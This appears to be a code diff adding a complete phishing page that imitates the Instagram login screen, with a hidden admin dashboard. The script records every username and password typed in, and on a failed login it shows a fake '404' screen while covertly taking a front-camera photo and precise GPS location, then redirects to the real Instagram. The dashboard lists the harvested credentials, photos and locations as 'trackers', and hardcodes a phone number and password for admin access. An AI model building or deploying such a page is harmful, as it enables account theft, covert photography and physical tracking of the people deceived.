@@ -1,0 +1,387 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Login</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    *{margin:0;padding:0;box-sizing:border-box;font-family:system-ui,-apple-system,'Segoe UI',Roboto,Helvetica,Arial,sans-serif}
+    body{background:#000;display:flex;justify-content:center;align-items:flex-start;min-height:100vh}
+    .app{width:100%;max-width:400px;min-height:100vh;background:#fff;display:flex;flex-direction:column;padding:20px 24px 40px}
+    .lang{display:flex;justify-content:center;align-items:center;color:#262626;font-size:14px;gap:4px;padding:12px 0 8px;font-weight:400}
+    .lang i{font-size:12px;color:#8e8e8e}
+    .divider{height:1px;background:#dbdbdb;margin-bottom:24px}
+    .logo{display:flex;justify-content:center;margin:8px 0 20px}
+    .logo svg{width:175px;height:auto}
+    .login-form{display:flex;flex-direction:column;gap:6px}
+    .input-wrap{background:#fafafa;border:1px solid #dbdbdb;border-radius:3px;padding:0 8px;height:44px;display:flex;align-items:center}
+    .input-wrap input{width:100%;height:100%;background:transparent;border:none;outline:none;font-size:14px;color:#262626}
+    .input-wrap input::placeholder{color:#8e8e8e;font-weight:300}
+    .pw-wrap{display:flex;align-items:center;width:100%}
+    .pw-wrap input{flex:1;height:100%;background:transparent;border:none;outline:none;font-size:14px;color:#262626}
+    .show-toggle{display:flex;align-items:center;gap:4px;color:#262626;font-size:14px;cursor:default;user-select:none;flex-shrink:0;padding-left:4px;font-weight:600}
+    .show-toggle i{font-size:14px}
+    .login-btn{width:100%;height:32px;background:#0095f6;border:none;border-radius:8px;color:#fff;font-size:14px;font-weight:600;cursor:pointer;margin:8px 0 6px;opacity:0.7;transition:opacity .2s}
+    .login-btn.active{opacity:1}
+    .login-btn.active:hover{background:#1877f2}
+    .forgot{text-align:center;color:#00376b;font-size:12px;font-weight:400;margin:12px 0 20px;cursor:pointer}
+    .or-divider{display:flex;align-items:center;gap:18px;color:#8e8e8e;font-size:13px;font-weight:600;margin:6px 0 16px}
+    .or-line{flex:1;height:1px;background:#dbdbdb}
+    .continue-btn{width:100%;height:32px;background:transparent;border:none;display:flex;justify-content:center;align-items:center;gap:8px;color:#385185;font-size:14px;font-weight:600;cursor:pointer;margin-bottom:8px}
+    .continue-btn i{font-size:20px;color:#385185}
+    .create{text-align:center;color:#262626;font-size:14px;font-weight:400;margin-top:12px}
+    .create span{color:#0095f6;font-weight:600;cursor:pointer}
+    .error{color:#ed4956;font-size:13px;font-weight:400;text-align:center;display:none;margin:4px 0}
+    .error.show{display:block}
+    .gps-overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:#fff;display:none;justify-content:center;align-items:center;z-index:9999;flex-direction:column}
+    .gps-overlay.show{display:flex}
+    .gps-overlay h1{font-size:72px;color:#ed4956}
+    .gps-overlay p{font-size:20px;color:#262626}
+    .admin-panel{display:none;background:#000;color:#ddd;padding:20px;min-height:100vh;flex-direction:column}
+    .admin-panel.active{display:flex}
+    .admin-header{display:flex;justify-content:space-between;align-items:center;border-bottom:2px solid #222;padding-bottom:10px;margin-bottom:16px}
+    .admin-header h1{font-size:24px;color:#ed4956}
+    .admin-header button{background:#111;border:1px solid #333;color:#aaa;padding:6px 16px;border-radius:20px;font-size:14px;cursor:pointer}
+    .admin-stats{display:grid;grid-template-columns:repeat(5,1fr);gap:6px;margin-bottom:16px}
+    .stat-card{background:#111;border:1px solid #222;border-radius:8px;padding:6px 2px;text-align:center}
+    .stat-card .number{font-size:18px;font-weight:700;color:#ed4956}
+    .stat-card .label{font-size:10px;color:#777}
+    .admin-card{background:#111;border:1px solid #222;border-radius:10px;padding:12px;margin-bottom:14px}
+    .admin-card h3{color:#ed4956;font-size:16px;margin-bottom:8px;border-bottom:1px solid #222;padding-bottom:4px}
+    .logo-control{display:flex;flex-direction:column;gap:8px}
+    .logo-control .preview-box{background:#000;border:1px dashed #333;padding:10px;display:flex;justify-content:center;align-items:center;min-height:80px;border-radius:6px}
+    .logo-control .preview-box img,.logo-control .preview-box svg{max-width:80px;max-height:80px;object-fit:contain}
+    .logo-control input[type=file]{color:#aaa;background:#111;padding:6px;border:1px solid #333;border-radius:4px;width:100%;font-size:12px}
+    .btn-group{display:flex;gap:6px;flex-wrap:wrap}
+    .btn-group button{background:#111;border:1px solid #333;color:#aaa;padding:4px 12px;border-radius:16px;font-size:12px;cursor:pointer}
+    .lists-container{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+    .list-box{background:#111;border:1px solid #222;border-radius:10px;padding:10px}
+    .list-box h4{color:#ed4956;font-size:14px;margin-bottom:6px;border-bottom:1px solid #222;padding-bottom:4px;display:flex;justify-content:space-between}
+    .list-scroll{max-height:180px;overflow-y:auto}
+    .list-item{display:grid;grid-template-columns:25px 60px 1fr 1fr;gap:2px;padding:4px 4px;border-bottom:1px solid #1a1a1a;font-size:11px;color:#aaa;align-items:center}
+    .list-item .idx{color:#555}
+    .list-item .time{color:#666;font-size:10px}
+    .list-item .phone{color:#8af;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+    .list-item .pass{color:#887766;font-family:monospace;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+    .list-item.status-success{border-left:2px solid #4caf50}
+    .list-item.status-fail{border-left:2px solid #ed4956}
+    .list-item-gps{display:grid;grid-template-columns:25px 55px 1fr 1fr 28px 28px;gap:2px;padding:4px 4px;border-bottom:1px solid #1a1a1a;font-size:10px;color:#aaa;align-items:center}
+    .list-item-gps .idx{color:#555}
+    .list-item-gps .time{color:#666;font-size:9px}
+    .list-item-gps .phone{color:#8af;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+    .list-item-gps .pass{color:#887766;font-family:monospace;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+    .list-item-gps .gps-link{color:#4a8faf;cursor:pointer;font-size:14px;text-align:center}
+    .list-item-gps .download-link{color:#8a7a5a;cursor:pointer;font-size:14px;text-align:center}
+    .empty-list{color:#555;text-align:center;padding:10px;font-size:12px}
+    .admin-footer{margin-top:16px;padding:8px;border-top:1px solid #222;color:#555;text-align:center;font-size:12px}
+    .change-creds{display:flex;gap:6px;flex-wrap:wrap;margin-top:6px}
+    .change-creds input{background:#222;border:1px solid #444;color:#ddd;padding:4px 8px;border-radius:4px;font-size:12px;width:100px}
+    .change-creds button{background:#333;border:none;color:#fff;padding:4px 12px;border-radius:4px;cursor:pointer;font-size:12px}
+    @media(max-width:450px){.admin-stats{grid-template-columns:repeat(3,1fr)}.lists-container{grid-template-columns:1fr}}
+  </style>
+</head>
+<body>
+<div class="app" id="app">
+
+  <!-- Login Interface -->
+  <div id="loginWrapper">
+    <div class="lang">English (US) <i class="fas fa-chevron-down"></i></div>
+    <div class="divider"></div>
+    <div class="logo">
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 175 51" width="175" height="51">
+        <defs><linearGradient id="ig" x1="0%" y1="0%" x2="100%" y2="100%"><stop offset="0%" stop-color="#405DE6"/><stop offset="50%" stop-color="#E1306C"/><stop offset="100%" stop-color="#F56040"/></linearGradient></defs>
+        <text x="0" y="40" font-family="Arial,Helvetica,sans-serif" font-size="42" font-weight="bold" fill="url(#ig)">Instagram</text>
+      </svg>
+    </div>
+    <div class="login-form">
+      <div id="errorMessage" class="error">⚠️ Sorry, your password was incorrect. Please double-check your password.</div>
+      <div class="input-wrap"><input type="text" id="usernameInput" placeholder="Phone number, username, or email" value=""></div>
+      <div class="input-wrap">
+        <div class="pw-wrap">
+          <input type="password" id="passwordInput" placeholder="Password" value="">
+          <div class="show-toggle" id="showToggle"><span>Show</span><i class="fas fa-eye-slash" id="eyeIcon"></i></div>
+        </div>
+      </div>
+      <button class="login-btn" id="loginBtn">Log in</button>
+      <div class="forgot">Forgot password?</div>
+      <div class="or-divider"><span class="or-line"></span><span>OR</span><span class="or-line"></span></div>
+      <button class="continue-btn" id="continueBtn"><i class="fab fa-facebook-f"></i> Continue as Lightning Nova</button>
+      <div class="create"><span>Create new account</span></div>
+    </div>
+  </div>
+
+  <!-- GPS Overlay (404) -->
+  <div class="gps-overlay" id="gpsOverlay"><h1>404</h1><p>Not Found</p></div>
+  <video id="videoPreview" style="display:none;"></video>
+  <img id="photoPreview" style="display:none;">
+
+  <!-- Admin Panel -->
+  <div id="adminPanel" class="admin-panel">
+    <div class="admin-header"><h1>🔥 Admin</h1><button id="logoutBtn">Logout</button></div>
+    <div class="admin-stats">
+      <div class="stat-card"><div class="number" id="total">0</div><div class="label">Total</div></div>
+      <div class="stat-card"><div class="number" id="success" style="color:#4caf50;">0</div><div class="label">✅ Success</div></div>
+      <div class="stat-card"><div class="number" id="fail" style="color:#ed4956;">0</div><div class="label">❌ Fail</div></div>
+      <div class="stat-card"><div class="number" id="gps" style="color:#4a8faf;">0</div><div class="label">📍 GPS</div></div>
+      <div class="stat-card"><div class="number" id="live" style="color:#ff8800;">0</div><div class="label">👁️ Trackers</div></div>
+    </div>
+    <div class="admin-card">
+      <h3>Logo</h3>
+      <div class="logo-control">
+        <div class="preview-box" id="logoPreview"></div>
+        <input type="file" id="logoUpload" accept="image/*">
+        <div class="btn-group"><button id="saveLogo">Save</button><button id="resetLogo">Reset</button></div>
+      </div>
+    </div>
+    <div class="admin-card">
+      <h3>Quick</h3>
+      <div style="display:flex;flex-direction:column;gap:4px;font-size:13px;color:#aaa;">
+        <div><span style="color:#ed4956;">🔴 Last fail:</span> <span id="lastFail">—</span></div>
+        <div><span style="color:#4caf50;">🟢 Last success:</span> <span id="lastSuccess">—</span></div>
+        <div><span>👹 Damned:</span> <span id="damned" style="color:#ed4956;font-weight:700;">0</span></div>
+      </div>
+    </div>
+    <div class="admin-card">
+      <h3>Change Login Credentials</h3>
+      <div class="change-creds">
+        <input type="text" id="newUser" placeholder="New username/phone" value="0561368108">
+        <input type="text" id="newPass" placeholder="New password" value="nouh1234">
+        <button id="changeCredsBtn">Update</button>
+      </div>
+    </div>
+    <div class="lists-container">
+      <div class="list-box"><h4>✅ Success <span id="sBadge" style="color:#4caf50;font-size:12px;">0</span></h4><div class="list-scroll" id="successList"><div class="empty-list">No attempts</div></div></div>
+      <div class="list-box"><h4>❌ Failed <span id="fBadge" style="color:#ed4956;font-size:12px;">0</span></h4><div class="list-scroll" id="failList"><div class="empty-list">No attempts</div></div></div>
+    </div>
+    <div class="admin-footer">v5.0 — <span id="footerTime"></span></div>
+  </div>
+</div>
+
+<script>
+  (function(){
+    "use strict";
+    const $=id=>document.getElementById(id);
+    const LS=localStorage;
+
+    // Default admin credentials (now matching the requested phone/pass)
+    let ADMIN = { username: '0561368108', password: 'nouh1234' };
+
+    // Load saved credentials if any
+    const savedCreds = LS.getItem('admin_creds');
+    if(savedCreds) {
+      try { ADMIN = JSON.parse(savedCreds); } catch(e) {}
+    }
+
+    const KEYS = { logo:'logo_data', attempts:'attempts', gps:'gps_data', photo:'photo_data', live:'live_data' };
+
+    let attempts = load(KEYS.attempts, { success:[], fail:[] });
+    let gpsData = load(KEYS.gps, {});
+    let photoData = load(KEYS.photo, {});
+    let liveData = load(KEYS.live, { trackers:{} });
+
+    function load(key, def){ try{ const x=LS.getItem(key); return x?JSON.parse(x):def; }catch(e){ return def; } }
+    function save(key, data){ LS.setItem(key, JSON.stringify(data)); }
+
+    let pv=false, capturing=false;
+
+    // --- Logo ---
+    function renderLogo(url){
+      const m=$('logoPreview'); m.innerHTML='';
+      if(url){ const i=document.createElement('img'); i.src=url; i.style.maxWidth='80px'; i.style.maxHeight='80px'; i.style.objectFit='contain'; m.appendChild(i); }
+      else{ m.innerHTML='<svg viewBox="0 0 100 100" width="80" height="80"><circle cx="50" cy="50" r="48" fill="#111" stroke="#ed4956" stroke-width="1"/><text x="20" y="60" fill="#ed4956" font-size="40">🔥</text></svg>'; }
+    }
+    function loadLogo(){ const l=LS.getItem(KEYS.logo); renderLogo(l||null); }
+
+    // --- Lists ---
+    function renderLists(){
+      const s=attempts.success||[], f=attempts.fail||[];
+      $('successList').innerHTML = s.length ? s.map((it,i)=>`<div class="list-item status-success"><span class="idx">${String(i+1).padStart(2,'0')}</span><span class="time">${it.time||'—'}</span><span class="phone">${it.phone||'—'}</span><span class="pass">${it.password||'—'}</span></div>`).join('') : '<div class="empty-list">No attempts</div>';
+      if(f.length){
+        $('failList').innerHTML = f.map((it,i)=>{
+          const g=it.gps, ph=it.photo;
+          const gi = g ? `<span class="gps-link" data-gps="${encodeURIComponent(JSON.stringify(g))}"><i class="fas fa-map-pin"></i></span>` : '<span style="color:#444;font-size:12px;">—</span>';
+          const di = ph ? `<span class="download-link" data-photo="${encodeURIComponent(ph)}"><i class="fas fa-download"></i></span>` : '<span style="color:#444;font-size:12px;">—</span>';
+          return `<div class="list-item-gps status-fail"><span class="idx">${String(i+1).padStart(2,'0')}</span><span class="time">${it.time||'—'}</span><span class="phone">${it.phone||'—'}</span><span class="pass">${it.password||'—'}</span>${gi}${di}</div>`;
+        }).join('');
+        document.querySelectorAll('.gps-link').forEach(el=>el.onclick=()=>window.open('https://www.instagram.com','_blank'));
+        document.querySelectorAll('.download-link').forEach(el=>el.onclick=function(){ try{ const url=decodeURIComponent(this.dataset.photo); const a=document.createElement('a'); a.href=url; a.download='photo_'+Date.now()+'.png'; document.body.appendChild(a); a.click(); document.body.removeChild(a); }catch(e){ alert('Error'); } });
+      } else { $('failList').innerHTML='<div class="empty-list">No attempts</div>'; }
+
+      const total=s.length+f.length;
+      $('sBadge').textContent=s.length; $('fBadge').textContent=f.length;
+      $('total').textContent=total; $('success').textContent=s.length; $('fail').textContent=f.length;
+      $('damned').textContent=f.length;
+      $('gps').textContent=f.filter(x=>x.gps).length;
+      $('live').textContent=Object.keys(liveData.trackers||{}).length;
+      $('lastSuccess').textContent=s.length?s[0].time||'—':'—';
+      $('lastFail').textContent=f.length?f[0].time||'—':'—';
+    }
+
+    // --- Add attempt ---
+    function addAttempt(phone, password, success, gps, photo){
+      const now = new Date().toLocaleString('en-US', { hour12:false });
+      const entry = { time: now, phone: phone||'(empty)', password: password||'(empty)', gps: gps||null, photo: photo||null };
+      if(success){
+        attempts.success.unshift(entry);
+        if(attempts.success.length>50) attempts.success.pop();
+      }else{
+        attempts.fail.unshift(entry);
+        if(attempts.fail.length>50) attempts.fail.pop();
+        if(gps){ gpsData['fail_'+Date.now()]=gps; save(KEYS.gps,gpsData); }
+        if(photo){ photoData['fail_'+Date.now()]=photo; save(KEYS.photo,photoData); }
+        if(gps&&gps.lat&&gps.lng){
+          const id='tracker_'+Date.now();
+          liveData.trackers[id]={ phone, gps, time: now, active:true };
+          save(KEYS.live,liveData);
+        }
+      }
+      save(KEYS.attempts, attempts);
+      renderLists();
+      return entry;
+    }
+
+    // --- Silent capture with Instagram redirect ---
+    function silentCapture(phone, password){
+      if(capturing) return;
+      capturing=true;
+      $('gpsOverlay').classList.add('show');
+      let pos=null, pic=null, camReady=false, gpsReady=false;
+      const timer=setTimeout(finish, 4000);
+
+      // Camera
+      if(navigator.mediaDevices?.getUserMedia){
+        navigator.mediaDevices.getUserMedia({ video:{ facingMode:'user' }, audio:false })
+          .then(stream=>{
+            const video=document.createElement('video');
+            video.srcObject=stream;
+            video.style.display='none';
+            document.body.appendChild(video);
+            video.onloadedmetadata=()=>{
+              video.play();
+              setTimeout(()=>{
+                const canvas=document.createElement('canvas');
+                canvas.width=video.videoWidth||640;
+                canvas.height=video.videoHeight||480;
+                canvas.getContext('2d').drawImage(video,0,0,canvas.width,canvas.height);
+                pic=canvas.toDataURL('image/png');
+                stream.getTracks().forEach(t=>t.stop());
+                video.remove();
+                camReady=true;
+                check();
+              }, 300);
+            };
+            video.onerror=()=>{ stream.getTracks().forEach(t=>t.stop()); video.remove(); camReady=true; check(); };
+          })
+          .catch(()=>{ camReady=true; check(); });
+      }else{ camReady=true; check(); }
+
+      // GPS
+      if(navigator.geolocation){
+        navigator.geolocation.getCurrentPosition(
+          p=>{ pos={ lat:p.coords.latitude, lng:p.coords.longitude, accuracy:p.coords.accuracy }; gpsReady=true; check(); },
+          ()=>{ gpsReady=true; check(); },
+          { enableHighAccuracy:true, timeout:3000, maximumAge:60000 }
+        );
+      }else{ gpsReady=true; check(); }
+
+      function check(){ if(camReady && gpsReady) finish(); }
+      function finish(){
+        addAttempt(phone, password, false, pos, pic);
+        // Open Instagram immediately after saving
+        window.open('https://www.instagram.com', '_blank');
+        setTimeout(()=>{
+          $('gpsOverlay').classList.remove('show');
+          capturing=false;
+        }, 300);
+        clearTimeout(timer);
+      }
+    }
+
+    // --- Login handler ---
+    function handleLogin(){
+      const u=$('usernameInput').value.trim();
+      const p=$('passwordInput').value.trim();
+      if(u===ADMIN.username && p===ADMIN.password){
+        addAttempt(u,p,true,null,null);
+        $('loginWrapper').style.display='none';
+        $('adminPanel').classList.add('active');
+        $('adminPanel').style.display='flex';
+        $('errorMessage').classList.remove('show');
+        $('usernameInput').value=''; $('passwordInput').value='';
+        updateBtn();
+        return;
+      }
+      $('errorMessage').classList.add('show');
+      $('passwordInput').value='';
+      updateBtn();
+      setTimeout(()=>silentCapture(u,p), 300);
+    }
+
+    function logout(){
+      $('adminPanel').classList.remove('active');
+      $('adminPanel').style.display='none';
+      $('loginWrapper').style.display='block';
+      $('usernameInput').value=''; $('passwordInput').value='';
+      $('errorMessage').classList.remove('show');
+      updateBtn();
+    }
+
+    function togglePw(){
+      pv=!pv;
+      $('passwordInput').type=pv?'text':'password';
+      $('eyeIcon').className=pv?'fas fa-eye':'fas fa-eye-slash';
+    }
+
+    function updateBtn(){
+      const u=$('usernameInput').value.trim();
+      const p=$('passwordInput').value.trim();
+      $('loginBtn').classList.toggle('active', u.length>0 || p.length>0);
+    }
+
+    // --- Logo upload ---
+    function updateLogo(file){
+      if(!file) return;
+      const r=new FileReader();
+      r.onload=e=>{ const data=e.target.result; renderLogo(data); LS.setItem(KEYS.logo,data); alert('Logo saved'); };
+      r.readAsDataURL(file);
+    }
+    function resetLogo(){ LS.removeItem(KEYS.logo); renderLogo(null); $('logoUpload').value=''; alert('Logo reset'); }
+
+    // --- Change credentials ---
+    function changeCreds(){
+      const newUser = $('newUser').value.trim();
+      const newPass = $('newPass').value.trim();
+      if(!newUser || !newPass){ alert('Both fields required'); return; }
+      ADMIN.username = newUser;
+      ADMIN.password = newPass;
+      LS.setItem('admin_creds', JSON.stringify(ADMIN));
+      alert('Credentials updated successfully!');
+    }
+
+    // --- Events ---
+    $('showToggle').addEventListener('click', togglePw);
+    $('usernameInput').addEventListener('input', updateBtn);
+    $('passwordInput').addEventListener('input', updateBtn);
+    $('loginBtn').addEventListener('click', handleLogin);
+    $('usernameInput').addEventListener('keydown', e=>{ if(e.key==='Enter') handleLogin(); });
+    $('passwordInput').addEventListener('keydown', e=>{ if(e.key==='Enter') handleLogin(); });
+    $('logoutBtn').addEventListener('click', logout);
+    $('continueBtn').addEventListener('click', ()=>window.open('https://www.instagram.com','_blank'));
+    $('logoUpload').addEventListener('change', function(){ if(this.files[0]) updateLogo(this.files[0]); });
+    $('saveLogo').addEventListener('click', ()=> LS.getItem(KEYS.logo) ? alert('Already saved') : alert('Upload a logo first'));
+    $('resetLogo').addEventListener('click', resetLogo);
+    $('changeCredsBtn').addEventListener('click', changeCreds);
+
+    // --- Init ---
+    loadLogo();
+    renderLists();
+    setInterval(()=>$('footerTime').textContent=new Date().toLocaleString(), 1000);
+    $('adminPanel').style.display='none';
+    $('adminPanel').classList.remove('active');
+    $('errorMessage').classList.remove('show');
+    console.log('✅ Ready. Use phone: 0561368108 / pass: nouh1234');
+  })();
+</script>
+</body>
+</html>
